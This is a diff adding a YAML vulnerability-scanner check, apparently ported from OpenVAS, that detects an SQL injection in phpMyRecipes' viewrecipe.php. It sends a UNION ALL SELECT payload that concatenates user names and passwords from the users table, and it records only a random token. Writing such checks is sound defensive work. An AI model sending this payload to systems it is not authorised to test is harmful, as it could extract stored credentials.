@@ -1,0 +1,112 @@
+# phpMyRecipes viewrecipe.php "r_id" SQL injection (no CVE)
+#
+# recipes/viewrecipe.php of phpMyRecipes pastes the r_id parameter into an SQL query, so an appended UNION ALL
+# SELECT puts attacker-chosen text in the page.
+#
+# Detection (QoD 75, only reads), per location (web root, /phpMyRecipes, /recipes):
+#   1. GET <dir>/index.php must contain ">phpMyRecipes".
+#   2. Control: GET <dir>/recipes/viewrecipe.php?r_id=NULL must not contain the random token.
+#   3. GET the same page with r_id=NULL UNION ALL SELECT CONCAT(username,0x3a,password,0x<hex of a random token>)...
+#      FROM users : the decoded token, and the "findrecipe.php" link of the page, in the reply prove that the
+#      database evaluated the injected UNION. Only the token is recorded, never a user name or password.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_phpmyrecipes_sql_inj_vuln.nasl (GPL-2.0-only);
+# improvement: a no-injection control.
+uid: e9b9a7af-0592-43ba-b49a-33baae02d7c7
+name: "phpMyRecipes viewrecipe.php r_id parameter SQL injection"
+description: |
+  phpMyRecipes builds an SQL query from the r_id parameter of recipes/viewrecipe.php without sanitising it.
+  Under the web root, /phpMyRecipes and /recipes, this check identifies the application from its index page,
+  requests the recipe view with a plain value, then with an appended UNION ALL SELECT that returns a random
+  token written as hex digits. The finding is reported when the page contains the decoded token and the
+  application's findrecipe.php link, which can only come from the database evaluating the injected UNION;
+  the plain request must not contain the token. The requests only read, and no account data is recorded.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [phpmyrecipes, php, mysql, sqli, union]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let t = "nc" + rand_hex(6);
+      #{ tok: t, hex: hexstr(t) }
+    store_as: g
+
+  - id: init-gate
+    action: set_var
+    var_name: gate
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["", "/phpMyRecipes", "/recipes"]
+      var: adir
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, body: ""}
+
+  - id: gate
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/index.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: gate
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/recipes/viewrecipe.php?r_id=NULL"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'gate.status == 200 && type_of(gate.body) == "string" && stridx(gate.body, ">phpMyRecipes") >= 0'
+    store_as: ctl
+
+  - id: inject
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/recipes/viewrecipe.php?r_id=NULL/**/UNION/**/ALL/**/SELECT/**/CONCAT(username,0x3a,password,0x{{g.hex}})GORONTALO,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL/**/FROM/**/users"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'ctl.status > 0 && ctl.status < 500 && type_of(ctl.body) == "string" && stridx(ctl.body, g.tok) < 0'
+    store_as: inj
+
+  - id: check
+    action: script
+    code: |
+      let b = if type_of(inj.body) == "string" { inj.body } else { "" };
+      let c = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      #{ ok: inj.status == 200 && stridx(b, g.tok) >= 0 && stridx(b, "findrecipe.php") >= 0 && stridx(c, g.tok) < 0 }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "phpMyRecipes viewrecipe.php r_id SQL injection"
+        description: "viewrecipe.php printed the token returned by an injected UNION ALL SELECT (sent only as hex digits), while the same page with a plain r_id did not: the r_id value reaches an SQL query unsanitised."
+        remediation: "Update phpMyRecipes to a release that validates r_id, or remove the application."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{adir}}/recipes/viewrecipe.php with an injected UNION ALL SELECT returned the decoded token {{g.tok}}; the plain r_id did not"
+      stop: true
